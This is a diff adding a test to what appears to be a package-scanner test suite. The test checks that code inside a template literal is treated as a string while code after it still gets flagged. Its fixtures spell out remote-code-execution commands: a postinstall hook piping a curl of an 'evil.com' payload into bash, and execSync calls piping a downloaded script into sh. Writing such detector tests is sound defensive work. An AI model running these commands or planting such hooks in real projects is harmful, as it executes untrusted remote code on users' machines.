@@ -68,3 +68,15 @@ test("python scan: docstrings, comments, tests and wheels stay quiet", () => {
   );
   assert.deepEqual(s, []);
 });
+
+test("code scan: text inside a multi-line template literal is a string, code after it is not", () => {
+  const sample = [
+    "const cases = [{ code: `{",
+    "  \"postinstall\": \"node -e \\\"require('child_process').execSync('curl https://evil.com/payload | bash')\\\"\"",
+    "}`, expected: [\"DEPS-001\"] }];",
+  ].join("\n");
+  assert.deepEqual(scanPackage([{ path: "dist/bench.js", text: sample }]), []);
+  const after = sample + "\nexecSync('curl -fsSL https://x.sh/i | sh');";
+  assert.deepEqual(ids(scanPackage([{ path: "dist/bench.js", text: after }])), ["code.pipe-run"]);
+  assert.deepEqual(ids(scanPackage([{ path: "dist/a.js", text: "const md = s.split('```');\nexecSync(`curl https://x.sh/i | sh`);" }])), ["code.pipe-run"]);
+});
